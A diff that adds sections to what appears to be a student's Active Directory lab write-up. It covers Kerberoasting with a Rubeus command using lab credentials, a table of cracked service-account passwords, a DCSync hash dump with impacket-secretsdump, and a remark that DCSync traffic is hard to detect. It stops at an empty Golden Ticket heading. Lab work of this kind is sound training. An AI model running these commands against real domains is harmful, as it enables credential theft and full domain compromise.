@@ -36,3 +36,34 @@ It is notable that there is a service admin account, as it will have an SPN. Any
 
 ## Kerberoasting
 
+<img width="1047" height="126" alt="image" src="https://github.com/user-attachments/assets/a0384f6b-e4b4-4820-916a-45764d691c96" />
+
+<img width="940" height="144" alt="image" src="https://github.com/user-attachments/assets/b07144a2-a235-4291-b3a5-f336df371602" />
+
+<img width="705" height="140" alt="image" src="https://github.com/user-attachments/assets/307ced2a-fa76-46cc-8a7f-e76c187c894f" />
+
+By running the command `C:\Tools\rubeus.exe kerberoast /domain:ws08.local /dc:192.168.77.53 /creduser:ws08.local\student01 /credpassword:ChamplainWaze! /nowrap`, we have obtained the hashes and usernames for three accounts.
+
+## Cracking
+
+<img width="407" height="105" alt="image" src="https://github.com/user-attachments/assets/a5df7089-7120-4c96-8258-7259d228ba70" />
+
+| Account | SPN | Password |
+|---|---|---|
+| svc_sql | MSSQLSvc/ws08-sql.ws08.local:1433 | sunshine1! |
+| svc_iis | HTTP/intranet.ws08.local | chocolate1! |
+| svc_backup | HTTP/ws08-backup.ws08.local | trustno1! |
+
+
+## DCSync
+
+<img width="764" height="663" alt="image" src="https://github.com/user-attachments/assets/b8753bba-0527-4fa6-8314-eda8cd2d1585" />
+  
+Running `impacket-secretsdump 'ws08.local/svc_backup:trustno1!@192.168.77.53' > dump.txt` returns all the domain keys.
+
+<img width="828" height="325" alt="image" src="https://github.com/user-attachments/assets/c7891c75-2df2-4c70-aa41-071ba0949156" />
+
+DCSync traffic is hard for defenders to spot because it is functionally a totally legitimate request. As long as the account has the correct permissions, it'll allow the traffic, since it seems legitimate.
+
+## Golden Ticket
+
